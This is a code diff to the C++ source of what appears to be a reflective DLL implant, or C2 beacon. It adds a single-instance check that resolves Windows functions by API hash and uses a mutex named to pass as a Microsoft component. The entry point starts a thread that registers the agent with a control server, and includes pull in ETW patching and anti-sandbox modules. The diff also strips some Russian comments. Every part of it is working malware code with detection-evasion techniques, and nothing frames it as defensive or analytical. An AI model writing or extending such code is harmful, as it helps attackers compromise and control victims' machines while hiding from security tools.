@@ -5,14 +5,32 @@
 #include "core/agent.h"
 #include "core/AgentConfig.h"
 #include "core/GetTargetInfo.h"
+#include "api_resolver/resolver.h"
 #include "Utils/etw_patching.h"
 #include "anti-sandbox/antisandbox.h"
 
 extern "C" HINSTANCE hAppInstance;
 
-// ---------------------------------------------------------------------------
-// BeaconThread — логика бикона в отдельном потоке (без main()).
-// ---------------------------------------------------------------------------
+#define ERROR_ALREADY_EXISTS_ 183
+
+static bool AlreadyRunning() {
+    PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL, false);
+    if (!k32) return false;
+
+    typedef HANDLE (WINAPI* pCreateMutexW)(LPSECURITY_ATTRIBUTES, BOOL, LPCWSTR);
+    typedef DWORD  (WINAPI* pGetLastError)();
+
+    pCreateMutexW MyCreateMutexW = (pCreateMutexW)GetExportByHash(k32, H_CREATEMUTEXW);
+    pGetLastError MyGetLastError = (pGetLastError)GetExportByHash(k32, H_GETLASTERROR);
+    if (!MyCreateMutexW || !MyGetLastError) return false;
+
+    static HANDLE g_mutex = nullptr;
+    g_mutex = MyCreateMutexW(nullptr, FALSE, L"Local\\Microsoft\\InputHost_Mtx");
+    if (!g_mutex) return false;
+
+    return MyGetLastError() == ERROR_ALREADY_EXISTS_;
+}
+
 static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
     (void)lpParameter;
 
@@ -21,7 +39,6 @@ static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
     AgentConfig cfg = GetAgentConfig();
     TargetInfo  info = {};
 
-    // Регистрируемся: выходим на ПЕРВОМ успехе, не копим провалы.
     bool registered = false;
     for (int i = 0; i < 5; i++) {
         MyString id = RegisterAgent(info, cfg);
@@ -38,9 +55,6 @@ static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
     return 0;
 }
 
-// ---------------------------------------------------------------------------
-// DllMain — точка входа reflective DLL.
-// ---------------------------------------------------------------------------
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD dwReason, LPVOID lpReserved) {
     BOOL bReturnValue = TRUE;
     switch (dwReason) {
@@ -51,6 +65,10 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD dwReason, LPVOID lpReserved) {
 
         case DLL_PROCESS_ATTACH: {
             hAppInstance = hinstDLL;
+
+            if (AlreadyRunning())
+                break;
+
             HANDLE hThread = CreateThread(NULL, 0, BeaconThread, NULL, 0, NULL);
             if (hThread)
                 CloseHandle(hThread);
